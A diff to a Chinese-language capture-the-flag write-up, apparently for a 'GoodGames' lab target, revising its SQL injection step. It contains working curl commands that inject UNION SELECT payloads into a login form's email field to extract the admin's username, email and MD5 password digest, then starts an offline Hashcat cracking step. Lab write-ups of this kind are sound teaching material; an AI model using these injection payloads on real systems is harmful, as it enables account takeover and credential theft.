@@ -44,24 +44,32 @@ query = (
 
 由于 `email` 没有作为独立参数绑定，攻击者可以改变查询结构。当前数据库使用 SQLite，登录查询返回四列。可以通过 UNION 将第二个 SELECT 的结果合并到原查询中，并把管理员密码摘要放入账户页面会显示的字段。
 
-下面的请求使用一个已知管理员邮箱作为查询条件，并通过 UNION SELECT 将管理员摘要放入返回记录的 username 字段：
+先使用 UNION SELECT 将管理员记录中的 username 与 email 放入普通账户页面会显示的字段。这里通过 username 条件选择管理员记录，不需要预先知道管理员邮箱：
 
 ~~~bash
 $ curl -i -c main-cookies.txt -b main-cookies.txt \
-  --data-urlencode "email=admin@goodgames.trytopwn.test' UNION SELECT 1,password,email,password FROM user WHERE email='admin@goodgames.trytopwn.test' -- " \
+  --data-urlencode "email=missing@goodgames.test' UNION SELECT 1,username,email,password FROM user WHERE username='admin' -- " \
   --data-urlencode "password=not-the-password" \
   "$BASE_URL/login"
+
+$ curl -sS -b main-cookies.txt "$BASE_URL/account" | grep -Eo 'Welcome, admin|admin@goodgames.trytopwn.test'
+Welcome, admin
+admin@goodgames.trytopwn.test
 ~~~
 
-应用返回到 `/account` 的重定向，并建立普通站点的会话。查看账户页面：
+这确认了管理员记录的用户名和邮箱。随后把 password 列放到 username 字段，再通过同一个账户页面读取摘要：
 
 ~~~bash
+$ curl -i -c main-cookies.txt -b main-cookies.txt \
+  --data-urlencode "email=missing@goodgames.test' UNION SELECT 1,password,email,password FROM user WHERE username='admin' -- " \
+  --data-urlencode "password=not-the-password" \
+  "$BASE_URL/login"
+
 $ curl -sS -b main-cookies.txt "$BASE_URL/account" | grep -o 'Welcome, [0-9a-f]\{32\}'
 Welcome, 2b22337f218b2d82dfc3b6f77e7cb8ec
 ~~~
 
 返回值是管理员账户的 32 位十六进制密码摘要。它来自数据库查询结果，而不是静态页面或前端 JavaScript。
-
 ## 3. 离线恢复管理员口令
 
 数据库中的摘要使用 MD5。将摘要保存到文件，使用 Hashcat 的 MD5 模式进行离线字典恢复：
